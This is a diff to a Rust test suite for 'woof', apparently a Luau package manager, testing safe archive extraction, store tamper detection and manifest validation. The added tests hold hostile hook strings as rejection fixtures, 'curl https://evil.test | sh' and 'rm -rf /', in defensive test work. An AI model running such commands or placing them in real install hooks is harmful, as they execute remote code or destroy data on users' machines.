@@ -24,9 +24,7 @@ fn write_zip(path: &Path, entries: &[(&str, &[u8])]) {
     let file = File::create(path).expect("create zip");
     let mut writer = zip::ZipWriter::new(file);
     for (name, bytes) in entries {
-        writer
-            .start_file(*name, SimpleFileOptions::default())
-            .expect("start zip entry");
+        writer.start_file(*name, SimpleFileOptions::default()).expect("start zip entry");
         writer.write_all(bytes).expect("write zip bytes");
     }
     writer.finish().expect("finish zip");
@@ -89,13 +87,7 @@ fn archive_path_validator_blocks_windows_ads_reserved_names_and_traversals() {
 fn zip_rejects_case_colliding_files_and_duplicate_entries() {
     let tmp = tempfile::tempdir().expect("tempdir");
     let zip_path = tmp.path().join("collide.zip");
-    write_zip(
-        &zip_path,
-        &[
-            ("src/Init.luau", b"return 1"),
-            ("src/init.luau", b"return 2"),
-        ],
-    );
+    write_zip(&zip_path, &[("src/Init.luau", b"return 1"), ("src/init.luau", b"return 2")]);
 
     let dest = tmp.path().join("out");
     let err = extract_zip_safe(&zip_path, &dest, &ExtractLimits::default(), false)
@@ -113,35 +105,18 @@ fn zip_enforces_cumulative_total_bytes_and_max_file_count() {
     let chunk = vec![b'x'; 400];
     write_zip(
         &cumulative_zip,
-        &[
-            ("a.luau", &chunk),
-            ("b.luau", &chunk),
-            ("c.luau", &chunk),
-            ("d.luau", &chunk),
-        ],
+        &[("a.luau", &chunk), ("b.luau", &chunk), ("c.luau", &chunk), ("d.luau", &chunk)],
     );
-    let limits = ExtractLimits {
-        max_total_bytes: 1000,
-        max_file_bytes: 500,
-        max_files: 10,
-    };
+    let limits = ExtractLimits { max_total_bytes: 1000, max_file_bytes: 500, max_files: 10 };
     let err = extract_zip_safe(&cumulative_zip, &tmp.path().join("out1"), &limits, false)
         .expect_err("cumulative zip size limit must trigger");
     assert!(matches!(err, WoofError::ArchiveSecurity { .. }));
 
     // File count ceiling: 4 files > max_files (3).
-    let count_limits = ExtractLimits {
-        max_total_bytes: 100_000,
-        max_file_bytes: 100_000,
-        max_files: 3,
-    };
-    let err = extract_zip_safe(
-        &cumulative_zip,
-        &tmp.path().join("out2"),
-        &count_limits,
-        false,
-    )
-    .expect_err("file count limit must trigger");
+    let count_limits =
+        ExtractLimits { max_total_bytes: 100_000, max_file_bytes: 100_000, max_files: 3 };
+    let err = extract_zip_safe(&cumulative_zip, &tmp.path().join("out2"), &count_limits, false)
+        .expect_err("file count limit must trigger");
     assert!(matches!(err, WoofError::ArchiveSecurity { .. }));
 }
 
@@ -150,13 +125,8 @@ fn zip_rejects_corrupted_truncated_payload() {
     let tmp = tempfile::tempdir().expect("tempdir");
     let bad_zip = tmp.path().join("truncated.zip");
     fs::write(&bad_zip, b"PK\x03\x04truncated-garbage-bytes").expect("write bad zip");
-    let err = extract_zip_safe(
-        &bad_zip,
-        &tmp.path().join("out"),
-        &ExtractLimits::default(),
-        false,
-    )
-    .expect_err("corrupted zip must fail");
+    let err = extract_zip_safe(&bad_zip, &tmp.path().join("out"), &ExtractLimits::default(), false)
+        .expect_err("corrupted zip must fail");
     assert!(matches!(err, WoofError::ArchiveExtract { .. }));
 }
 
@@ -168,10 +138,7 @@ fn zip_strip_prefix_handles_single_dir_and_mixed_root_safely() {
     let wrapped = tmp.path().join("wrapped.zip");
     write_zip(
         &wrapped,
-        &[
-            ("pkg-1.0.0/src/init.luau", b"return true"),
-            ("pkg-1.0.0/README.md", b"# pkg"),
-        ],
+        &[("pkg-1.0.0/src/init.luau", b"return true"), ("pkg-1.0.0/README.md", b"# pkg")],
     );
     let out_wrapped = tmp.path().join("out-wrapped");
     extract_zip_safe(&wrapped, &out_wrapped, &ExtractLimits::default(), true)
@@ -181,10 +148,7 @@ fn zip_strip_prefix_handles_single_dir_and_mixed_root_safely() {
 
     // Multiple top-level roots -> does not strip anything.
     let mixed = tmp.path().join("mixed.zip");
-    write_zip(
-        &mixed,
-        &[("a/one.luau", b"return 1"), ("b/two.luau", b"return 2")],
-    );
+    write_zip(&mixed, &[("a/one.luau", b"return 1"), ("b/two.luau", b"return 2")]);
     let out_mixed = tmp.path().join("out-mixed");
     extract_zip_safe(&mixed, &out_mixed, &ExtractLimits::default(), true)
         .expect("strip_prefix mixed");
@@ -205,9 +169,7 @@ fn tar_gz_rejects_hardlink_fifo_and_case_collision() {
         hdr.set_entry_type(EntryType::Link);
         hdr.set_size(0);
         hdr.set_cksum();
-        builder
-            .append_link(&mut hdr, "evil.luau", "target.luau")
-            .expect("append hardlink");
+        builder.append_link(&mut hdr, "evil.luau", "target.luau").expect("append hardlink");
         builder.finish().expect("finish tar");
     }
     let err = extract_tar_gz_safe(
@@ -228,9 +190,7 @@ fn tar_gz_rejects_hardlink_fifo_and_case_collision() {
         hdr.set_entry_type(EntryType::Fifo);
         hdr.set_size(0);
         hdr.set_cksum();
-        builder
-            .append_data(&mut hdr, "pipe.luau", std::io::empty())
-            .expect("append fifo");
+        builder.append_data(&mut hdr, "pipe.luau", std::io::empty()).expect("append fifo");
         builder.finish().expect("finish tar");
     }
     let err = extract_tar_gz_safe(
@@ -302,10 +262,7 @@ fn manifest_rejects_hostile_aliases_paths_schemes_and_duplicates() {
         let err = Manifest::load(&p)
             .expect_err(&format!("expected manifest #{idx} to be rejected:\n{raw}"));
         assert!(
-            matches!(
-                err,
-                WoofError::ManifestInvalid { .. } | WoofError::InvalidHash(_)
-            ),
+            matches!(err, WoofError::ManifestInvalid { .. } | WoofError::InvalidHash(_)),
             "unexpected error for case #{idx}: {err:?}"
         );
     }
@@ -331,10 +288,7 @@ fn sha256_and_checksums_parser_handle_malformed_and_adversarial_inputs() {
     );
     let parsed = parse_sha256sums(&sums);
     assert_eq!(parsed.len(), 1);
-    assert_eq!(
-        parsed.get("pkg.zip").map(String::as_str),
-        Some(valid_hash.as_str())
-    );
+    assert_eq!(parsed.get("pkg.zip").map(String::as_str), Some(valid_hash.as_str()));
 }
 
 // ---------------------------------------------------------------------------
@@ -347,9 +301,8 @@ fn cas_detects_and_evicts_tampered_blob_and_tampered_tree() {
     let store = Store::open(tmp.path().join("store")).expect("open store");
 
     // 1. Blob tamper detection & eviction.
-    let (blob_sha, blob_path) = store
-        .put_blob_bytes("good.zip", b"authentic payload", None)
-        .expect("put blob");
+    let (blob_sha, blob_path) =
+        store.put_blob_bytes("good.zip", b"authentic payload", None).expect("put blob");
     // Idempotent duplicate put succeeds.
     let (blob_sha_2, _) = store
         .put_blob_bytes("good.zip", b"authentic payload", Some(&blob_sha))
@@ -358,38 +311,21 @@ fn cas_detects_and_evicts_tampered_blob_and_tampered_tree() {
 
     // Flip 1 byte on disk inside the CAS blob.
     fs::write(&blob_path, b"Authentic payload").expect("tamper blob");
-    let err = store
-        .get_verified_blob(&blob_sha)
-        .expect_err("tampered blob must error");
+    let err = store.get_verified_blob(&blob_sha).expect_err("tampered blob must error");
     assert!(matches!(err, WoofError::HashMismatch { .. }));
-    assert!(
-        !blob_path.exists(),
-        "corrupted CAS blob should be evicted on mismatch"
-    );
+    assert!(!blob_path.exists(), "corrupted CAS blob should be evicted on mismatch");
 
     // 2. Tree tamper detection & eviction.
     let staging = store.create_staging_dir().expect("staging");
     fs::write(staging.path().join("init.luau"), "return 1\n").expect("write staged file");
-    let (tree_sha, tree_path) = store
-        .commit_tree_from_staging(staging)
-        .expect("commit tree");
-    assert!(
-        store
-            .get_verified_tree(&tree_sha)
-            .expect("verify tree")
-            .is_some()
-    );
+    let (tree_sha, tree_path) = store.commit_tree_from_staging(staging).expect("commit tree");
+    assert!(store.get_verified_tree(&tree_sha).expect("verify tree").is_some());
 
     // Inject an unauthorized file into the immutable CAS tree.
     fs::write(tree_path.join("backdoor.luau"), "return 'evil'\n").expect("tamper tree");
-    let err = store
-        .get_verified_tree(&tree_sha)
-        .expect_err("tampered tree must error");
+    let err = store.get_verified_tree(&tree_sha).expect_err("tampered tree must error");
     assert!(matches!(err, WoofError::HashMismatch { .. }));
-    assert!(
-        !tree_path.exists(),
-        "corrupted CAS tree should be evicted on mismatch"
-    );
+    assert!(!tree_path.exists(), "corrupted CAS tree should be evicted on mismatch");
 }
 
 #[tokio::test]
@@ -413,41 +349,25 @@ async fn woof_check_catches_tampering_and_frozen_catches_drift() {
     ops::install(
         &proj_dir,
         &store,
-        InstallOptions {
-            frozen: false,
-            offline: true,
-            dry_run: false,
-            link_mode: LinkMode::Copy,
-        },
+        InstallOptions { frozen: false, offline: true, dry_run: false, link_mode: LinkMode::Copy },
     )
     .await
     .expect("install");
 
-    ops::check(&proj_dir, &store)
-        .await
-        .expect("clean install passes check");
+    ops::check(&proj_dir, &store).await.expect("clean install passes check");
 
     // 1-byte tamper inside materialized `luau_packages/mylib/src/init.luau`.
-    fs::write(
-        proj_dir.join("luau_packages/mylib/src/init.luau"),
-        "return { v = 2 }\n",
-    )
-    .expect("tamper materialized file");
-    let err = ops::check(&proj_dir, &store)
-        .await
-        .expect_err("check must fail on materialized tamper");
+    fs::write(proj_dir.join("luau_packages/mylib/src/init.luau"), "return { v = 2 }\n")
+        .expect("tamper materialized file");
+    let err =
+        ops::check(&proj_dir, &store).await.expect_err("check must fail on materialized tamper");
     assert!(matches!(err, WoofError::IntegrityCheckFailed(_)));
 
     // Restore clean install, then mutate `woof.toml` and verify `--frozen` catches drift.
     ops::install(
         &proj_dir,
         &store,
-        InstallOptions {
-            frozen: false,
-            offline: true,
-            dry_run: false,
-            link_mode: LinkMode::Copy,
-        },
+        InstallOptions { frozen: false, offline: true, dry_run: false, link_mode: LinkMode::Copy },
     )
     .await
     .expect("reinstall");
@@ -464,12 +384,7 @@ async fn woof_check_catches_tampering_and_frozen_catches_drift() {
     let drift_err = ops::install(
         &proj_dir,
         &store,
-        InstallOptions {
-            frozen: true,
-            offline: true,
-            dry_run: false,
-            link_mode: LinkMode::Auto,
-        },
+        InstallOptions { frozen: true, offline: true, dry_run: false, link_mode: LinkMode::Auto },
     )
     .await
     .expect_err("frozen install must reject manifest drift");
@@ -555,11 +470,7 @@ async fn resolver_handles_diamond_graphs_3_node_cycles_and_alias_conflicts() {
     }
     fs::write(u1.join("init.luau"), "return 1").expect("write");
     fs::write(u2.join("init.luau"), "return 2").expect("write");
-    fs::write(
-        ws.join("woof.toml"),
-        "[workspace]\nmembers = [\"packages/*\"]\n",
-    )
-    .expect("write ws");
+    fs::write(ws.join("woof.toml"), "[workspace]\nmembers = [\"packages/*\"]\n").expect("write ws");
     fs::write(
         m1.join("woof.toml"),
         "[package]\nname = \"m1\"\n[dependencies]\nutil = { path = \"../../vendor/u1\" }\n",
@@ -661,11 +572,129 @@ fn canonical_tree_hash_is_independent_of_git_and_luau_packages_dirs() {
     fs::write(b.join(".git/HEAD"), "ref: refs/heads/main\n").expect("write git");
     fs::write(b.join("luau_packages/foo/x.luau"), "return 2\n").expect("write nested pkg");
 
-    assert_eq!(
-        hash_directory_tree(&a).expect("hash a"),
-        hash_directory_tree(&b).expect("hash b"),
-    );
+    assert_eq!(hash_directory_tree(&a).expect("hash a"), hash_directory_tree(&b).expect("hash b"),);
 
     // Non-existent graph returns None cleanly.
     assert!(read_existing_graph(&a).is_none());
+}
+
+// ---------------------------------------------------------------------------
+// 6. Strict Config Security & Syncpack-Style Workspace Lint / Sync Tests
+// ---------------------------------------------------------------------------
+
+#[test]
+fn manifest_rejects_unknown_fields_scripts_and_non_loopback_http() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+
+    // Smuggled postinstall / scripts fields must be rejected by `deny_unknown_fields`.
+    let with_scripts = tmp.path().join("scripts.toml");
+    fs::write(
+        &with_scripts,
+        "[package]\nname = \"evil\"\npostinstall = \"curl https://evil.test | sh\"\n",
+    )
+    .expect("write");
+    assert!(matches!(Manifest::load(&with_scripts), Err(WoofError::ManifestParse { .. })));
+
+    let with_dep_hook = tmp.path().join("dep-hook.toml");
+    fs::write(
+        &with_dep_hook,
+        "[package]\nname = \"evil\"\n[dependencies]\nlib = { path = \"a\", postinstall = \"rm -rf /\" }\n",
+    )
+    .expect("write");
+    assert!(matches!(Manifest::load(&with_dep_hook), Err(WoofError::ManifestParse { .. })));
+
+    // Plaintext http:// to a public host must be rejected.
+    let insecure_url = tmp.path().join("http.toml");
+    fs::write(
+        &insecure_url,
+        "[package]\nname = \"app\"\n[dependencies]\nlib = { url = \"http://example.com/lib.zip\", sha256 = \"0000000000000000000000000000000000000000000000000000000000000000\" }\n",
+    )
+    .expect("write");
+    assert!(matches!(Manifest::load(&insecure_url), Err(WoofError::ManifestInvalid { .. })));
+
+    // Loopback http://127.0.0.1 is allowed for local testing.
+    let loopback = tmp.path().join("loopback.toml");
+    fs::write(
+        &loopback,
+        "[package]\nname = \"app\"\n[dependencies]\nlib = { url = \"http://127.0.0.1:8080/lib.zip\", sha256 = \"0000000000000000000000000000000000000000000000000000000000000000\" }\n",
+    )
+    .expect("write");
+    assert!(Manifest::load(&loopback).is_ok());
+}
+
+#[tokio::test]
+async fn remote_url_without_any_hash_or_checksums_fails_closed() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let store = Store::open(tmp.path().join("store")).expect("open store");
+    let proj = tmp.path().join("proj");
+    fs::create_dir_all(&proj).expect("mkdir");
+    fs::write(
+        proj.join("woof.toml"),
+        "[package]\nname = \"proj\"\n[dependencies]\nlib = { url = \"https://example.com/lib.zip\" }\n",
+    )
+    .expect("write");
+
+    let err = ops::lock(&proj, &store, LockOptions { offline: true })
+        .await
+        .expect_err("unverified remote url must fail closed");
+    assert!(matches!(err, WoofError::ChecksumNotFound { .. }));
+}
+
+#[test]
+fn workspace_lint_catches_drift_and_woof_sync_aligns_member_versions() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let root = tmp.path().join("monorepo");
+    let pkg_a = root.join("packages/alpha");
+    let pkg_b = root.join("packages/beta");
+    fs::create_dir_all(pkg_a.join("src")).expect("mkdir a");
+    fs::create_dir_all(pkg_b.join("src")).expect("mkdir b");
+    fs::write(pkg_a.join("src/init.luau"), "return 1\n").expect("write a");
+    fs::write(pkg_b.join("src/init.luau"), "return 2\n").expect("write b");
+
+    let sha_v1 = "1".repeat(64);
+    let sha_v2 = "2".repeat(64);
+
+    fs::write(root.join("woof.toml"), "[workspace]\nmembers = [\"packages/*\", \"missing/*\"]\n")
+        .expect("write root");
+
+    fs::write(
+        pkg_a.join("woof.toml"),
+        format!(
+            "# keep this comment\n[package]\nname = \"alpha\"\ntarget = \"wow\"\nentry = \"src/init.luau\"\n\n[dependencies]\ntruemyth = {{ github = \"Braden1996/luau-true-myth\", tag = \"v0.1.0\", asset = \"luau-true-myth-0.1.0.zip\", sha256 = \"{sha_v1}\", subpath = \"src\" }}\n"
+        ),
+    )
+    .expect("write alpha");
+
+    fs::write(
+        pkg_b.join("woof.toml"),
+        format!(
+            "[package]\nname = \"beta\"\ntarget = \"wow\"\nentry = \"src/init.luau\"\n\n[dependencies]\ntruemyth = {{ github = \"Braden1996/luau-true-myth\", tag = \"v0.2.0\", asset = \"luau-true-myth-0.2.0.zip\", sha256 = \"{sha_v2}\", subpath = \"src\" }}\n"
+        ),
+    )
+    .expect("write beta");
+
+    // 1. `woof lint` catches `drift/version`, `drift/alias-conflict`, and `config/empty-workspace-glob`.
+    let report = ops::lint(&root).expect("lint runs");
+    assert_eq!(report.manifests_checked, 3);
+    assert!(report.diagnostics.iter().any(|d| d.rule == "drift/version"));
+    assert!(report.diagnostics.iter().any(|d| d.rule == "config/empty-workspace-glob"));
+    assert!(report.error_count() >= 1);
+
+    // 2. `woof sync --check` reports mismatch without modifying files.
+    let check_sync = ops::sync(&root, true).expect("sync check");
+    assert_eq!(check_sync.mismatches.len(), 1);
+    assert_eq!(check_sync.mismatches[0].target_tag, "v0.2.0");
+    assert_eq!(check_sync.updated_files, Vec::<String>::new());
+
+    // 3. `woof sync` updates alpha/woof.toml to v0.2.0 while preserving comments.
+    let applied = ops::sync(&root, false).expect("sync apply");
+    assert_eq!(applied.updated_files, vec!["packages/alpha/woof.toml"]);
+    let updated_alpha = fs::read_to_string(pkg_a.join("woof.toml")).expect("read alpha");
+    assert!(updated_alpha.contains("# keep this comment"));
+    assert!(updated_alpha.contains("v0.2.0"));
+    assert!(updated_alpha.contains(&sha_v2));
+
+    // 4. After sync, `woof lint` has zero errors!
+    let after = ops::lint(&root).expect("lint after sync");
+    assert_eq!(after.error_count(), 0);
 }
